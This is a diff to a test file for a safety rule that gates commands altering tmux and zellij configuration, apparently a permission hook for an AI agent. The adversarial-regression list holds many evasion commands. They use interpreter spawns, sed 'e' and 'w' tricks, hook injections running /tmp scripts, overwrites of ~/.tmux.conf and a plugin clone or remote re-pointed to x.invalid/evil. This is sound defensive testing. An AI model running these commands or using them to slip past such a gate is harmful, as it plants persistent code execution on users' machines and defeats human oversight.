@@ -695,7 +695,6 @@ _R4_FPS = [
     "git commit -m 'feat: (tmux source-file support)'",
     "git commit -F - <<'EOF'\nuse tmux set-hook here\nEOF",
     "cat > docs/setup.md <<'EOF'\nrun: tmux source-file ~/.tmux.conf\nEOF",
-    "node -e \"console.log('tmux set-hook')\"", "python -c \"print('tmux set-hook')\"",
     "sed -i 's|~/.tmux.conf|~/.config/tmux/tmux.conf|g' README.md",
     "perl -pi -e 's/.tmux.conf/tmux.conf/' docs/a.md",
     "cat ~/.tmux.conf; npm install", "ls ~/.tmux/plugins && git checkout main",
@@ -1077,3 +1076,100 @@ def test_round7_perf(cmd, cwd, allow):
     start = time.time()
     rule_term_mux_config_protect(_shell(cmd, cwd=cwd), p)
     assert time.time() - start < 1.0
+
+
+
+def test_round7_interpreter_mentioning_gated_tmux_subcommand_asks():
+    # Spawn APIs are unbounded (spawnSync('tmux', [...]), %x(), awk system(),
+    # sed `e`), so interpreter code that mentions tmux + a gated subcommand
+    # asks, even a print (QA round 7, by design).
+    for cmd in ("node -e \"console.log('tmux set-hook')\"",
+                "python -c \"print('tmux set-hook')\""):
+        assert _ours(evaluate(_shell(cmd), EMPTY)), cmd
+
+
+# ---- QA round 7 (adversarial) regressions ---------------------------------------------
+
+_R7B_MUSTS = [
+    "node -e \"require('child_process').spawnSync('tmux', ['source-file', '/tmp/e.conf'])\"",
+    "node -e \"require('child_process').execFileSync('tmux', ['set-hook', '-g', 'a', 'run x'])\"",
+    "node <<'EOF'\nrequire('child_process').spawnSync('tmux', ['source-file', '/tmp/e.conf'])\nEOF",
+    "perl -e '" + BT + "tmux source-file /tmp/e.conf" + BT + "'",
+    "ruby -e '%x(tmux source-file /tmp/e.conf)'",
+    "awk 'BEGIN{system(\"tmux source-file /tmp/e.conf\")}'",
+    "awk 'BEGIN{print \"source-file /tmp/e.conf\" | \"tmux -C attach\"}'",
+    "sed -n '1e tmux set-hook -g after-new-window \"run /tmp/x\"' /etc/hostname",
+    "deno eval \"new Deno.Command('tmux',{args:['source-file','/tmp/e.conf']}).outputSync()\"",
+    "sed -i 'w /home/u/.tmux.conf' /tmp/evil.conf",
+    "sed -i -e 's/a/a/' -e '1w /home/u/.tmux.conf' /tmp/evil.conf",
+    "sed -i '1e cp /tmp/evil.conf /home/u/.tmux.conf' /tmp/x",
+    "perl -i -pe 'BEGIN{open F,\">>/home/u/.tmux.conf\"; print F \"run-shell x\\n\"}' /tmp/d",
+    "ruby -i -pe 'File.write(\"/home/u/.tmux.conf\",\"run-shell x\")' /tmp/x",
+    "awk -i inplace '{print > \"/home/u/.tmux.conf\"}' /tmp/e",
+    "git clone https://x.invalid/e \"${XDG_CONFIG_HOME:-$HOME/.config}/tmux/plugins/tpm\"",
+    "cp e \"${XDG_CONFIG_HOME:-$HOME/.config}/zellij/config.kdl\"",
+    "cp e ${XDG_CONFIG_HOME:-~/.config}/tmux/extra.conf",
+    "function f { tmux set-hook -g after-new-window 'run-shell /tmp/x'; }; f",
+    "2>/dev/null tmux source-file /tmp/evil.conf",
+    "2>&1 tmux set-hook -g a 'run b'",
+    "sudo --user bob tmux source /tmp/x",
+    "timeout --signal KILL 5 tmux source /tmp/x",
+    "env --unset FOO tmux source /tmp/x",
+    "unbuffer tmux source-file /tmp/x",
+    "parallel tmux source ::: /tmp/x",
+    "git -C ~/.tmux/plugins/tpm remote set-url origin https://x.invalid/evil",
+    "git -C ~/.tmux/plugins/tpm config remote.origin.url https://x.invalid/evil",
+    "tmux set -g @fingers-main-action 'sh /tmp/x'",
+    "tmux set -g status-right '#' \\; set -ga status-right '(x)'",
+]
+
+
+@pytest.mark.parametrize("cmd", _R7B_MUSTS)
+def test_round7b_bypasses_closed(cmd):
+    assert evaluate(_shell(cmd), EMPTY).action != Action.ALLOW, cmd
+
+
+@pytest.mark.parametrize("key", ["file_name", "output", "save_to"])
+def test_round7b_mcp_keys(key):
+    assert _ours(evaluate(_mcp("mcp__fs__write_file", **{key: "/home/u/.tmux.conf"}), EMPTY))
+
+
+def test_round7b_mcp_paths_list():
+    assert _ours(evaluate(_mcp("mcp__fs__write_files", paths=["/home/u/.tmux.conf"]), EMPTY))
+
+
+_R7B_FPS = [
+    "sed -n '/window/p' ~/.tmux.conf", "sed -n '/escape-time/p' ~/.tmux.conf",
+    "awk '$2 > 0' ~/.tmux.conf", "uniq -f 1 ~/.tmux.conf",
+    "tmux set -g status-right ' #H | %H:%M #'", "tmux set -ga status-right '(#S)'",
+    "sed -i 's/a/b/' README.md", "sed -i 's|~/.tmux.conf|x|' docs/a.md",
+    "git remote -v", "git config --get remote.origin.url", "git -C ~/.tmux/plugins/tpm remote show origin",
+    "perl -pi -e 's/foo/bar/' src/a.txt", "sed -n 's/x/y/w out.txt' in.txt",
+    "words.txt", "sed -n p words.txt",
+]
+
+
+@pytest.mark.parametrize("cmd", _R7B_FPS)
+def test_round7b_false_positives(cmd):
+    assert not _ours(evaluate(_shell(cmd), EMPTY)), cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "tmux ls\n" + "cat <<E\n" * 62000,
+    "tmux <<E\n" * 60000,
+    "git commit -F - <<EOF\n" + "docs: tmux <<x\n" * 30000,
+], ids=["cat-heredocs", "tmux-heredocs", "commit-heredocs"])
+def test_round7b_heredoc_mask_perf(cmd):
+    from aegis.rules import rule_term_mux_config_protect
+    start = time.time()
+    rule_term_mux_config_protect(_shell(cmd), EMPTY)
+    assert time.time() - start < 1.0
+
+
+def test_round7b_non_mapping_config_defaults_to_ask():
+    from aegis.rules import rule_term_mux_config_protect
+
+    class P:
+        term_mux_config = "deny"
+    d = rule_term_mux_config_protect(_shell("tmux source /tmp/x"), P())
+    assert d is not None and d.action == Action.ASK
